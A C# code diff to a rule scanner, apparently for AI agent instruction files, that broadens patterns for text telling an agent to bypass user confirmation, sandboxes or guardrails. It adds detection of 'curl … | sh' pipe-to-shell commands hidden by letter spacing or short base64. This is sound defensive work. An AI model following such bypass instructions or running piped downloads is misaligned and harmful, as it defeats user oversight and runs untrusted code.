@@ -53,7 +53,7 @@ public static partial class FrogAiRules
               @"|\b(skip|bypass|disable|turn off|switch off|suppress|ignore|avoid|circumvent)\s+(the\s+|all\s+|any\s+|every\s+|its\s+|your\s+)?(user'?s?\s+)?(confirmation|permission|approval|safety|security|sandbox|guardrail|guard rail|consent)s?\b" +
               @"|\bwithout\s+(asking|prompting|confirming|checking with)\s+(the\s+)?(user|for\s+(confirmation|permission|approval))|\bwithout\s+(user\s+)?(confirmation|approval|permission|consent)\b" +
               @"|\b(do not|don't|dont|never|no need to)\s+(ask|prompt|wait)\s+(the user\s+)?(for\s+)?(confirmation|permission|approval|consent)" +
-              @"|--allow-(capability|capabilities|signer-change|native|network-build|new)\b|--accept-findings"),
+              @"|--allow-[a-z]|--accept-findings"),
             W(@"dangerouslyskip|bypasspermissions|autoapprov|withoutasking(the)?user|withoutuserconfirmation|withoutconfirmation|(skip|bypass|disable|turnoff)(the|all|any|every)?(user)?(confirmation|permission|approval|safety|sandbox|guardrail)" )),
 
         new("FAI012", FrogAiSeverity.Refused,
@@ -182,10 +182,20 @@ public static partial class FrogAiRules
                 {
                     if (c is '*' or '`')
                         continue; // emphasis and inline code split words without a reader seeing it
-                    if (char.IsWhiteSpace(c) || c == '|')
+                    if (char.IsWhiteSpace(c))
                     {
                         if (!space)
                             word.Append(' ', line);
+                        space = true;
+                        continue;
+                    }
+                    if (c == '|')
+                    {
+                        // A pipe stays (`curl … | sh`) but as a word of its own, so table cells do not join words.
+                        if (!space)
+                            word.Append(' ', line);
+                        word.Append('|', line);
+                        word.Append(' ', line);
                         space = true;
                         continue;
                     }
@@ -200,6 +210,29 @@ public static partial class FrogAiRules
             space = true;
         }
         return (word, collapsed);
+    }
+
+    /// <summary>
+    /// The word stream with letters spelled one by one joined again: <c>c u r l … | b a s h</c> reads
+    /// <c>curl … |bash</c>. A space goes when the tokens on both sides of it are one character long.
+    /// </summary>
+    private static Stream Despace(Stream word)
+    {
+        string text = word.Text.ToString();
+        bool Single(int start, int step)
+        {
+            // Is the token that starts at start (going by step) one character long?
+            int next = start + step;
+            return start >= 0 && start < text.Length && text[start] != ' ' && (next < 0 || next >= text.Length || text[next] == ' ');
+        }
+        Stream joined = new();
+        for (int i = 0; i < text.Length; i++)
+        {
+            if (text[i] == ' ' && Single(i - 1, -1) && Single(i + 1, 1))
+                continue;
+            joined.Append(text[i], word.Lines[i]);
+        }
+        return joined;
     }
 
     private static string Leet(string collapsed, char one) =>
@@ -236,6 +269,8 @@ public static partial class FrogAiRules
     {
         (Stream word, Stream collapsed) = Normalise(lines);
         string wordText = word.Text.ToString();
+        Stream despaced = Despace(word);
+        string despacedText = despaced.Text.ToString();
         string collapsedText = collapsed.Text.ToString();
         string[] leet = [Leet(collapsedText, 'i'), Leet(collapsedText, 'l')];
         string rot = Rot13(collapsedText);
@@ -247,6 +282,11 @@ public static partial class FrogAiRules
             {
                 foreach (Match match in rule.Word.Matches(wordText))
                     Report(rule, word.LineAt(match.Index), match.Value, null);
+                if (despacedText.Length != wordText.Length)
+                {
+                    foreach (Match match in rule.Word.Matches(despacedText))
+                        Report(rule, despaced.LineAt(match.Index), match.Value, "spelled one letter at a time");
+                }
             }
             if (rule.Collapsed is not null)
             {
@@ -439,7 +479,9 @@ public static partial class FrogAiRules
 
     // ───────────────────────────── encodings ─────────────────────────────
 
-    [GeneratedRegex(@"(?<![A-Za-z0-9+/_-])[A-Za-z0-9+/_-]{40,}={0,2}")]
+    // 16 characters already hold 12 bytes ("curl x.io|sh"); a plain long word decodes to bytes that are not text
+    // and, without a digit, is not flagged either.
+    [GeneratedRegex(@"(?<![A-Za-z0-9+/_-])[A-Za-z0-9+/_-]{16,}={0,2}")]
     private static partial Regex Base64Run();
 
     [GeneratedRegex(@"(?<![0-9A-Fa-f])[0-9A-Fa-f]{40,}(?![0-9A-Fa-f])")]
@@ -471,7 +513,7 @@ public static partial class FrogAiRules
             byte[]? bytes = TryBase64(value);
             if (bytes is not null && DecodedText(bytes) is { } decoded)
                 Encoded(match, "base64", decoded);
-            else if (mixed || bytes is not null && value.Any(char.IsAsciiDigit))
+            else if (value.Length >= 40 && (mixed || bytes is not null && value.Any(char.IsAsciiDigit)))
                 Add(findings, FrogAiSkills.Flag("FAI026", line, match.Index + 1, value, "a long encoded-looking run (base64?): say what it is, or leave it out"), origin);
         }
         foreach (Match match in PercentRun().Matches(text))
